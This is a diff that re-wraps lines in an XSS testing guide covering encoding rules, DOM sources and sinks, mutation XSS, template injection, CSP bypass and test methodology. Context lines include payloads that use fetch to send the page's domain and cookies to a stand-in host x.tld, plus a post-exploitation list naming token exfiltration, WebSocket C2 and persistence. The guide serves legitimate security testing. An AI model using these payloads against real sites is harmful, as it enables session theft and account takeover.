@@ -5,7 +5,9 @@ description: XSS testing covering reflected, stored, and DOM-based vectors with 
 
 # XSS
 
-Cross-site scripting persists because context, parser, and framework edges are complex. Treat every user-influenced string as untrusted until it is strictly encoded for the exact sink and guarded by runtime policy (CSP/Trusted Types).
+Cross-site scripting persists because context, parser, and framework edges are
+complex. Treat every user-influenced string as untrusted until it is strictly
+encoded for the exact sink and guarded by runtime policy (CSP/Trusted Types).
 
 ## Attack Surface
 
@@ -55,11 +57,15 @@ Cross-site scripting persists because context, parser, and framework edges are c
 ## Context Encoding Rules
 
 - **HTML text**: encode `< > & " '`
-- **Attribute value**: encode `" ' < > &` and ensure attribute quoted; avoid unquoted attributes
-- **URL/JS URL**: encode and validate scheme (allowlist https/mailto/tel); disallow javascript/data
+- **Attribute value**: encode `" ' < > &` and ensure attribute quoted; avoid
+  unquoted attributes
+- **URL/JS URL**: encode and validate scheme (allowlist https/mailto/tel);
+  disallow javascript/data
 - **JS string**: escape quotes, backslashes, newlines; prefer `JSON.stringify`
-- **CSS**: avoid injecting into style; sanitize property names/values; beware `url()` and `expression()`
-- **SVG/MathML**: treat as active content; many tags execute via onload or animation events
+- **CSS**: avoid injecting into style; sanitize property names/values; beware
+  `url()` and `expression()`
+- **SVG/MathML**: treat as active content; many tags execute via onload or
+  animation events
 
 ## Key Vulnerabilities
 
@@ -67,7 +73,8 @@ Cross-site scripting persists because context, parser, and framework edges are c
 
 **Sources**
 
-- `location.*` (hash/search), `document.referrer`, postMessage, storage, service worker messages
+- `location.*` (hash/search), `document.referrer`, postMessage, storage, service
+  worker messages
 
 **Sinks**
 
@@ -86,7 +93,8 @@ Exploit: `?q=<img src=x onerror=fetch('//x.tld/'+document.domain)>`
 
 ### Mutation XSS
 
-Leverage parser repairs to morph safe-looking markup into executable code (e.g., noscript, malformed tags):
+Leverage parser repairs to morph safe-looking markup into executable code (e.g.,
+noscript, malformed tags):
 
 ```html
 <noscript><p title="</noscript><img src=x onerror=alert(1)>
@@ -95,7 +103,8 @@ Leverage parser repairs to morph safe-looking markup into executable code (e.g.,
 
 ### Template Injection
 
-Server or client templates evaluating expressions (AngularJS legacy, Handlebars helpers, lodash templates):
+Server or client templates evaluating expressions (AngularJS legacy, Handlebars
+helpers, lodash templates):
 
 ```
 {{constructor.constructor('fetch(`//x.tld?c=`+document.cookie)')()}}
@@ -103,7 +112,8 @@ Server or client templates evaluating expressions (AngularJS legacy, Handlebars 
 
 ### CSP Bypass
 
-- Weak policies: missing nonces/hashes, wildcards, `data:` `blob:` allowed, inline events allowed
+- Weak policies: missing nonces/hashes, wildcards, `data:` `blob:` allowed,
+  inline events allowed
 - Script gadgets: JSONP endpoints, libraries exposing function constructors
 - Import maps or modulepreload lax policies
 - Base tag injection to retarget relative script URLs
@@ -130,7 +140,8 @@ Keep a compact set tuned per context:
 
 - Primary sink: `dangerouslySetInnerHTML`
 - Secondary: setting event handlers or URLs from untrusted input
-- Bypass patterns: unsanitized HTML through libraries; custom renderers using innerHTML
+- Bypass patterns: unsanitized HTML through libraries; custom renderers using
+  innerHTML
 
 ### Vue
 
@@ -171,26 +182,38 @@ Keep a compact set tuned per context:
 
 ## Post-Exploitation
 
-- Session/token exfiltration: prefer fetch/XHR over image beacons for reliability
+- Session/token exfiltration: prefer fetch/XHR over image beacons for
+  reliability
 - Real-time control: WebSocket C2 with strict command set
-- Persistence: service worker registration; localStorage/script gadget re-injection
-- Impact: role hijack, CSRF chaining, internal port scan via fetch, credential phishing overlays
+- Persistence: service worker registration; localStorage/script gadget
+  re-injection
+- Impact: role hijack, CSRF chaining, internal port scan via fetch, credential
+  phishing overlays
 
 ## Testing Methodology
 
-1. **Identify sources** - URL/query/hash/referrer, postMessage, storage, WebSocket, server JSON
+1. **Identify sources** - URL/query/hash/referrer, postMessage, storage,
+   WebSocket, server JSON
 2. **Trace to sinks** - Map data flow from source to sink
-3. **Classify context** - HTML node, attribute, URL, script block, event handler, JS eval-like, CSS, SVG
-4. **Assess defenses** - Output encoding, sanitizer, CSP, Trusted Types, DOMPurify config
-5. **Craft payloads** - Minimal payloads per context with encoding/whitespace/casing variants
-6. **Multi-channel** - Test across REST, GraphQL, WebSocket, SSE, service workers
+3. **Classify context** - HTML node, attribute, URL, script block, event
+   handler, JS eval-like, CSS, SVG
+4. **Assess defenses** - Output encoding, sanitizer, CSP, Trusted Types,
+   DOMPurify config
+5. **Craft payloads** - Minimal payloads per context with
+   encoding/whitespace/casing variants
+6. **Multi-channel** - Test across REST, GraphQL, WebSocket, SSE, service
+   workers
 
 ## Validation
 
-1. Provide minimal payload and context (sink type) with before/after DOM or network evidence
-2. Demonstrate cross-browser execution where relevant or explain parser-specific behavior
-3. Show bypass of stated defenses (sanitizer settings, CSP/Trusted Types) with proof
-4. Quantify impact beyond alert: data accessed, action performed, persistence achieved
+1. Provide minimal payload and context (sink type) with before/after DOM or
+   network evidence
+2. Demonstrate cross-browser execution where relevant or explain parser-specific
+   behavior
+3. Show bypass of stated defenses (sanitizer settings, CSP/Trusted Types) with
+   proof
+4. Quantify impact beyond alert: data accessed, action performed, persistence
+   achieved
 
 ## False Positives
 
@@ -215,9 +238,13 @@ Keep a compact set tuned per context:
 4. Validate defenses by configuration inspection and negative tests
 5. Prefer impact-driven PoCs (exfiltration, CSRF chain) over alert boxes
 6. Treat SVG/MathML as first-class active content; test separately
-7. Re-run tests under different transports and render paths (SSR vs CSR vs hydration)
-8. Test CSP/Trusted Types as features: attempt to violate policy and record the violation reports
+7. Re-run tests under different transports and render paths (SSR vs CSR vs
+   hydration)
+8. Test CSP/Trusted Types as features: attempt to violate policy and record the
+   violation reports
 
 ## Summary
 
-Context + sink decide execution. Encode for the exact context, verify at runtime with CSP/Trusted Types, and validate every alternative render path. Small payloads with strong evidence beat payload catalogs.
+Context + sink decide execution. Encode for the exact context, verify at runtime
+with CSP/Trusted Types, and validate every alternative render path. Small
+payloads with strong evidence beat payload catalogs.
